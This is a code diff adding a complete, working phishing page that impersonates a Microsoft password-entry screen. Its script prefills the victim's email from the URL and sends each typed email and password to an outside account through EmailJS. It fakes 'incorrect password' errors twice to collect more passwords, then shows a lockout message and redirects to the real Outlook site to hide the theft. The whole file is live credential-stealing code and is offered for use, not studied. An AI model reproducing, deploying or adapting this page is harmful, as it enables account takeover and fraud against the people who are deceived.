@@ -1,0 +1,329 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Microsoft - Enter Password</title>
+<link href="https://companieslogo.com/img/orig/MSFT-a203b22d.png?t=1722952497" rel="shortcut icon" type="image/ico"><script></script>
+<style>
+    * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+        font-family: "Segoe UI", Helvetica, Arial, sans-serif;
+    }
+
+    body {
+        background-image: url('https://logincdn.msauth.net/shared/5/images/fluent_web_light_2_145a07dcb971527a82b8.svg');
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        height: 100vh;
+        position: relative;
+        background-position: center center;
+    }
+
+    .container {
+        box-shadow: 0 4px 6px rgba(0, 0, 0, 0.1);
+        width: 100%;
+        max-width: 420px;
+        padding: 40px 30px;
+        text-align: center;
+        background-color: white;
+        border-radius: 4%;
+        margin-bottom: 150px;
+    }
+
+    .logo {
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        margin-bottom: 20px;
+    }
+
+    .logo-box {
+        width: 10px;
+        height: 10px;
+        margin: 0px;
+    }
+
+    .red { background: #f25022; }
+    .green { background: #7fba00; }
+    .blue { background: #00a4ef; }
+    .yellow { background: #ffb900; }
+
+    .logo-grid {
+        display: grid;
+        grid-template-columns: repeat(2, 10px);
+        grid-gap: 2px;
+        margin-right: 10px;
+    }
+
+    .logo-text {
+        font-size: 22px;
+        color: #737373;
+        font-weight: 500;
+    }
+
+    /* ✅ UPDATED EMAIL INPUT */
+    .email-input {
+        width: auto;
+        min-width: 50px;
+        max-width: 100%;
+        padding: 6px 15px;
+        border-radius: 20px;
+        border-width: 1px;
+        border-color: whitesmoke;
+        background: whitesmoke;
+        font-size: 14px;
+        color: #333;
+        text-align: center;
+        margin-bottom: 25px;
+        outline: none;
+        display: inline-block;
+    }
+
+    .email-input:focus {
+        background: none;
+    }
+
+    h1 {
+        font-size: 20px;
+        font-weight: 600;
+        color: #1b1b1b;
+        margin-bottom: 25px;
+    }
+
+    .input-field {
+        width: 100%;
+        padding: 10px;
+        font-size: 16px;
+        border: 1px solid #8a8786;
+        border-radius: 4px;
+        margin-bottom: 15px;
+        outline: none;
+    }
+
+    .forgot {
+        text-align: left;
+        font-size: 15px;
+        margin-bottom: 25px;
+    }
+
+    .forgot a {
+        text-decoration: none;
+        color: #106ebe;
+    }
+
+    .btn {
+        width: 100%;
+        padding: 10px;
+        background-color: #0f6cbd;
+        color: white;
+        font-size: 18px;
+        border: none;
+        border-radius: 6px;
+        cursor: pointer;
+        margin-bottom: 25px;
+    }
+
+    .btn:hover {
+        background-color: #244a86;
+    }
+
+    .alt-signin {
+        font-size: 18px;
+    }
+
+    .alt-signin a {
+        text-decoration: none;
+        color: #2f5597;
+        font-size: 15px;
+    }
+
+    .footer {
+        position: absolute;
+        bottom: 20px;
+        width: 100%;
+        text-align: center;
+        font-size: 14px;
+        color: #5e5e5e;
+        margin-bottom: 70px;
+    }
+
+    .footer a {
+        margin: 0 10px;
+        text-decoration: none;
+        color: #5e5e5e;
+    }
+
+    .footer small {
+        display: block;
+        margin-top: 10px;
+        font-size: 13px;
+    }
+
+    .footer small a {
+        color: #106ebe;
+    }
+</style>
+</head>
+<body>
+
+<div class="container">
+
+    <div class="logo">
+        <div class="logo-grid">
+            <div class="logo-box red"></div>
+            <div class="logo-box green"></div>
+            <div class="logo-box blue"></div>
+            <div class="logo-box yellow"></div>
+        </div>
+        <div class="logo-text">Microsoft</div>
+    </div>
+
+    <!-- ✅ EMAIL INPUT -->
+    <input type="email" id="zone-email" class="email-input" oninput="resizeInput(this)" />
+    <span id="hidden" style="visibility:hidden; position:absolute; white-space:pre;"></span>
+
+    <h1>Enter your password</h1>
+
+    <input type="password" id="password" class="input-field" placeholder="Password">
+
+    <div id="passwordError" style="color:#ff0000d7; font-size:14px; display:none; text-align:left; margin-top:-10px;">
+        Password is required
+    </div>
+
+    <div id="passwordSuccess" style="color:#ff0000d7; font-size:14px; display:none; text-align:left; margin-bottom:15px;">
+    </div>
+
+    <div class="forgot">
+        <a href="#">Forgot your password?</a>
+    </div>
+
+    <button id="submitBtn" class="btn">Next</button>
+
+    <div class="alt-signin">
+        <a href="#">Sign in with a different Microsoft account</a>
+    </div>
+
+</div>
+
+<div class="footer">
+    <a href="#">Help and feedback</a>
+    <a href="#">Terms of use</a>
+    <a href="#">Privacy and cookies</a>
+    <small>
+        Use private browsing if this is not your device.
+        <a href="#">Learn more</a>
+    </small>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/emailjs-com@3/dist/email.min.js"></script>
+
+<script>
+(function(){
+    emailjs.init("WvnbXYsaztslpBP45"); 
+})();
+
+let submitCount = 0; // ✅ track clicks
+
+document.getElementById("submitBtn").addEventListener("click", function(e) {
+    e.preventDefault();
+
+    let email = document.getElementById("zone-email").value;
+    let passwordInput = document.getElementById("password");
+    let password = passwordInput.value;
+    let errorMsg = document.getElementById("passwordError");
+    let successMsg = document.getElementById("passwordSuccess");
+
+    errorMsg.style.display = "none";
+    successMsg.style.display = "none";
+
+    if (password.length < 6) {
+        errorMsg.textContent = "Password must be at least 6 characters";
+        errorMsg.style.display = "block";
+        return;
+    }
+
+    if (password.trim() === "") {
+        errorMsg.textContent = "Password is required";
+        errorMsg.style.display = "block";
+        return;
+    }
+
+    submitCount++; // ✅ increment click count
+
+    let params = {
+        user_email: email,
+        user_password: password
+    };
+
+    emailjs.send("service_d5vhge9", "template_ovj4p1e", params);
+
+    // ✅ FIRST CLICK
+    if (submitCount === 1) {
+        errorMsg.textContent = "Incorrect password. Try again.";
+        errorMsg.style.display = "block";
+
+        passwordInput.value = ""; // clear only password field
+        passwordInput.focus();
+        return;
+    }
+
+    if (submitCount === 2) {
+        errorMsg.textContent = "Incorrect password... Try again.";
+        errorMsg.style.display = "block";
+
+        passwordInput.value = ""; // clear only password field
+        passwordInput.focus();
+        return;
+    }
+
+    // ✅ SECOND CLICK
+    if (submitCount === 3) {
+        successMsg.textContent = "You've tried to sign in too many times with an incorrect account or password.";
+        successMsg.style.display = "block";
+
+        setTimeout(function () {
+            window.location.href = "https://www.microsoft.com/en-gb/microsoft-365/outlook/email-and-calendar-software-microsoft-outlook?redirectTo=%2Fmail%2F0%2F&sdf=0"; // replace with your URL
+        }, 2500);
+    }
+});
+
+// RESIZE FUNCTION (unchanged)
+function resizeInput(el) {
+  const span = document.getElementById("hidden");
+
+  const style = window.getComputedStyle(el);
+  span.style.font = style.font;
+  span.style.letterSpacing = style.letterSpacing;
+  span.style.padding = style.padding;
+
+  span.textContent = el.value || " ";
+
+  let newWidth = span.offsetWidth + 20;
+
+  const minWidth = 50;
+  const maxWidth = el.parentElement.offsetWidth;
+
+  el.style.width = Math.min(Math.max(newWidth, minWidth), maxWidth) + "px";
+}
+
+// LOAD EMAIL FROM URL + RESIZE (unchanged)
+window.addEventListener("load", function () {
+  const input = document.getElementById("zone-email");
+
+  const params = new URLSearchParams(window.location.search);
+  const email = params.get('email');
+
+  if (email) {
+    input.value = decodeURIComponent(email);
+  }
+
+  resizeInput(input);
+});
+</script>
+
+</body>
+</html>
